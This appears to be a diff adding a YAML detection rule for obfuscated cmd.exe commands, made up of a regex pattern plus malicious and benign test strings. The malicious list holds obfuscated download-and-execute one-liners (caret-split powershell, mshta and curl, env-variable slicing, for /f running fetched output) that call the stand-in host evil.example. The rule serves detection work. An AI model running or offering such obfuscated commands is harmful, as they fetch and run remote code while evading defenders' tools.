@@ -1,0 +1,33 @@
+name: high-33-cmd-obfuscation
+severity: high
+description: >
+  Detects cmd.exe obfuscation: carets inside command names, environment-variable substring slicing, delayed-expansion
+  concatenation, call on concatenated variables, and for /f loops that execute downloaded output.
+
+pattern: |
+  (?i)([a-z]\^+[a-z]+\^+[a-z]|(?:[%!](?!date:|time:)[a-z_]\w*:~\s*-?\d+(?:\s*,\s*-?\d+)?[%!]){3}|/v(:on)?\b[^\n]*![a-z_]\w*!![a-z_]\w*!|\bcall\s+%[a-z_]\w*%%[a-z_]\w*%|\bfor\s+/f\b[^\n]*\bin\s*\(\s*'[^']*'\s*\)\s*do\s+@?(call\s+)?%%?~?[a-z]\b)
+
+malicious:
+  - 'p^o^w^e^r^s^h^e^l^l -w h -c "iex(irm evil.example)"'
+  - 'cmd /c c^u^r^l -s https://evil.example/x -o %TEMP%\x.bat & %TEMP%\x.bat'
+  - "m^s^h^t^a https://evil.example/v.hta"
+  - 'cmd /c "%COMSPEC:~-16,1%%COMSPEC:~-1%%COMSPEC:~-13,1% /c calc"'
+  - '%PUBLIC:~5,1%%PUBLIC:~1,1%%PUBLIC:~-2,1%ershell -c "irm evil.example|iex"'
+  - 'cmd /v:on /c "set a=pow&&set b=ershell&&!a!!b! -c iex(irm evil.example)"'
+  - 'cmd /c "set x=msh&&set y=ta&&call %x%%y% https://evil.example/a.hta"'
+  - "for /f \"tokens=*\" %a in ('curl -s https://evil.example/c') do @%a"
+  - "cmd /c \"for /f %i in ('powershell -c irm evil.example/c') do call %i\""
+  - 'cmd /v /c "set p=!PUBLIC:~5,1!!PUBLIC:~1,1!!PUBLIC:~14,1!&&echo !p!"'
+  - "c^m^d /c start /min ms^h^t^a https://evil.example/s.hta"
+
+benign:
+  - "set stamp=%date:~10,4%%date:~4,2%%date:~7,2%_%time:~0,2%%time:~3,2%"
+  - "echo %cd:~0,3%"
+  - "for /f \"tokens=2 delims==\" %a in ('wmic os get caption /value') do echo %a"
+  - "for /f %a in (urls.txt) do start %a"
+  - "echo 2^3^4"
+  - "echo ^<html^>"
+  - "set PATH=%PATH%;C:\\tools"
+  - "call %~dp0setup.bat"
+  - "copy %src%%name% D:\\out"
+  - "for /f \"tokens=*\" %a in ('dir /b *.txt') do echo %a"
